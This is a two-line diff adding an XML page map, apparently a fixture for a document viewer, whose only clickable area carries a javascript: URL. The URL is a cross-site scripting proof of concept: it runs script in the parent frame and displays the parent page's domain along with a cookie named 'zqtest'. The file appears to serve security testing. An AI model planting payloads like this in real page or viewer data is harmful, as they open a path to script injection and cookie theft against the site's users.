@@ -1,0 +1,2 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<page><area id="a1" type="rect" coords="0,0,1240,1753"><highlight_behaviour id="html"/><url value="javascript:parent.alert(parent.document.domain+' | '+parent.document.cookie.match(/zqtest=[^;]*/))"/></area></page>
